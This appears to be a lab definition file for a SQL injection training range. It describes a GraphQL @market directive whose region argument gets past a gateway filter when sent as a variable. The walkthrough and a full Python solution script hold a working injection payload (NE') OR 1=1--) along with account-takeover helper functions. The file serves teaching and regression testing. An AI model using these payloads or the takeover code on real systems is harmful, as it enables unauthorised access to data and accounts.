@@ -1,0 +1,320 @@
+# GQL-VH-02 — Market directive past the query filter
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/GQL-VH-02/solve.py, shown as the walkthrough's last step.
+id: GQL-VH-02
+order: 66
+title: Market directive past the query filter
+category: graphql-api
+technique: where
+techniques:
+- where
+api: graphql
+difficulty: Very Hard
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: A field directive's argument, a filter on the query text, and variables it never reads.
+scenario: Marketplace partners list NexaMart's catalogue by category. The @market(region:) field directive narrows the list
+  to what the stores of one region stock. A partner gateway in front of the Partner API refuses query text with quotes,
+  comments, separators or SQL keywords, and the region must start with a region code. Only released products should ever
+  be listed.
+objective: Make the catalogue list products that are not released yet (<code>is_released = 0</code>).
+application:
+  feature: partners.catalogue_market
+  feature_name: Partner API catalogue with @market
+  route: POST /partners/graphql (catalogue … @market)
+  parameter: region (argument of the @market directive)
+  query_context: String literal in … AND EXISTS (… WHERE i.product_id = p.id AND r.code = '…')
+  verbose_errors: false
+  entry_point: /partners
+completion:
+  validator: unreleased_rows
+  condition: The catalogue query returned at least one product with is_released = 0.
+  evidence: The query layer records the rows each injected statement returned; a product that is not released completes
+    the lab.
+prerequisites:
+- curl or Burp Suite, with the traffic of the tab the Launch button opened, and Python 3 for the script; the sandbox partner
+  key on the shop's Partner Hub page.
+- GQL-03 and WHR-02 help.
+learning_objectives:
+- Treat directive arguments as input, like field arguments.
+- Get past a filter on the GraphQL query text with variables.
+- Close a subquery and widen a WHERE clause on PostgreSQL.
+accounts: []
+hints:
+- The Partner Hub documents a directive. Where can a directive take its argument from?
+- The gateway reads the query text. Does it read the variables?
+- The region must start with a region code; what follows is not checked.
+- 'The region sits inside <code>EXISTS (… r.code = ''…'')</code>: close the quote and the bracket.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A shell helper for the requests below: <code>gq</code> posts one operation to the Partner API with the sandbox
+      partner key from the shop''s <b>Partner Hub</b> page (footer: Business › Partners) and builds the JSON body with Python,
+      so quotes in variables need no escaping.'
+    code: |-
+      K=nxp_sandbox_5c1e8a73d24f9b06e7a1   # X-Partner-Key, from the Partner Hub page (/partners)
+      gq() {  # gq '<query>' ['<variables as JSON>']
+        curl -s -b "$C" "$SHOP/partners/graphql" -H 'Content-Type: application/json' -H "X-Partner-Key: $K" --data "$(python3 -c 'import json,sys; print(json.dumps({"query": sys.argv[1], "variables": json.loads(sys.argv[2])}))' "$1" "${2:-{\}}")"; echo; }
+  - text: '<code>catalogue(category: "audio")</code> lists released products; with <code>@market(region: "NE")</code> only
+      those stocked in the Northeast.'
+    code: 'gq ''{ catalogue(category: "audio") @market(region: "NE") { id sku name } }'''
+  - text: A quote or a comment in the query text is refused (rule 944100 or 944110), and a region that does not start with
+      a region code is refused by the API.
+    code: 'gq "{ catalogue(category: \"audio\") @market(region: \"NE'') OR 1=1--\") { sku } }"   # GATEWAY_REJECTED'
+  - text: 'Directive arguments can be variables, and the gateway does not read variables. Close the quote and the <code>EXISTS</code>
+      bracket: unreleased products of every category appear. Solved.'
+    code: 'gq ''query($r: String!) { catalogue(category: "audio") @market(region: $r) { id sku name } }'' "{\"r\": \"NE'')
+      OR 1=1--\"}"'
+  - text: The complete solution script (<code>labs/GQL-VH-02/solve.py</code>, standard library only). It repeats every step
+      above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """GQL-VH-02: Market directive past the query filter. Complete solution script.
+
+      Lists unreleased products through the Partner API's catalogue. The region of the @market field directive is
+      concatenated after a prefix check; the partner gateway refuses quotes and comments in the query text, but a
+      directive argument can be a variable, and variables are not part of the query text.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      PARTNER_API = "/partners/graphql"
+
+
+      def partner_key(shop):
+          """The sandbox partner key, from the shop's Partner Hub page."""
+          m = re.search(r'id="partner-key">([^<]+)<', shop.request("GET", "/partners")[2])
+          if not m:
+              raise Failed("no sandbox partner key on the Partner Hub page")
+          return m.group(1).strip()
+
+
+      def gql(shop, key, query, variables=None, extensions=None):
+          """One Partner API operation, or a batch: a list of (query, variables) pairs. Returns (HTTP status, JSON)."""
+          if isinstance(query, list):
+              body = [{"query": q, "variables": v or {}} for q, v in query]
+          else:
+              body = {"query": query, "variables": variables or {}}
+              if extensions:
+                  body["extensions"] = extensions
+                  if query is None:
+                      del body["query"]
+          headers = {"Content-Type": "application/json"}
+          if key:
+              headers["X-Partner-Key"] = key
+          status, _, text = shop.request("POST", PARTNER_API, json.dumps(body), headers)
+          try:
+              return status, json.loads(text)
+          except ValueError:
+              raise Failed(f"HTTP {status}: {text[:200]}") from None
+
+
+      def errors(answer):
+          """The error messages of one answer, joined."""
+          return " | ".join(e.get("message", "") for e in (answer or {}).get("errors") or []) if isinstance(answer, dict) else ""
+
+
+      def data(answer, *path):
+          """answer["data"][path…], or None."""
+          value = answer.get("data") if isinstance(answer, dict) else None
+          for step in path:
+              if value is None:
+                  return None
+              value = value[step] if isinstance(step, int) else value.get(step)
+          return value
+
+
+      LISTING = "query($c: String!) { catalogue(category: $c) { id sku name } }"
+      MARKET = "query($c: String!, $r: String!) { catalogue(category: $c) @market(region: $r) { id sku name } }"
+
+
+      def solve(shop, args):
+          key = partner_key(shop)
+          released = data(gql(shop, key, LISTING, {"c": "audio"})[1], "catalogue") or []
+          stocked = data(gql(shop, key, MARKET, {"c": "audio", "r": "NE"})[1], "catalogue") or []
+          print(f"audio: {len(released)} released, {len(stocked)} stocked in NE", file=sys.stderr)
+          # 1. The region in the query text: the gateway reads it.
+          literal = "{ catalogue(category: \"audio\") @market(region: \"NE') OR 1=1--\") { sku } }"
+          print("in the query text:", errors(gql(shop, key, literal)[1]), file=sys.stderr)
+          print("not a region:", errors(gql(shop, key, MARKET, {"c": "audio", "r": "x' OR 1=1--"})[1]), file=sys.stderr)
+          # 2. As a variable, after a real region code: close the EXISTS and widen the WHERE clause.
+          _, answer = gql(shop, key, MARKET, {"c": "audio", "r": "NE') OR 1=1--"})
+          rows = data(answer, "catalogue") or []
+          known = {r["sku"] for r in released}
+          extra = [r["sku"] for r in rows if r["sku"] not in known]
+          if len(rows) <= len(released) or not extra:
+              raise Failed(f"no more products than the released ones: {errors(answer)}")
+          return f"{len(rows)} products listed, {len(extra)} beyond the released audio range"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the region argument of the @market directive on catalogue — sent to POST /partners/graphql.'
+- 'Feature: Partner API catalogue with @market.'
+- 'Defences: the partner key; the gateway''s query-text rules; the region must start with NE, MW, SO, WE or PN.'
+- While this lab runs in vulnerable mode the handler dispatches to catalogue_market() in vulnerable/api_graphql_hard.py;
+  otherwise the parameterised catalogue() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (… AND EXISTS (… WHERE i.product_id = p.id AND r.code = ''…'') ORDER
+  BY p.sku) and executed by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: the products listed (id, sku, name, price), or a generic GraphQL error.'
+root_cause: The directive's region is concatenated into SQL. The gateway inspects the query text only, and a GraphQL request
+  carries its values in variables as often as in the text.
+remediation: 'The secure build binds the region (and the category id). Filters on the query text are no defence: validate
+  values after variables are applied, at the resolver.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-GQL-VH-02
+  vulnerable: nexamart.storefront.vulnerable.api_graphql_hard.catalogue_market
+  secure: nexamart.storefront.repositories.api_hard.catalogue
+  solution_script: labs/GQL-VH-02/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
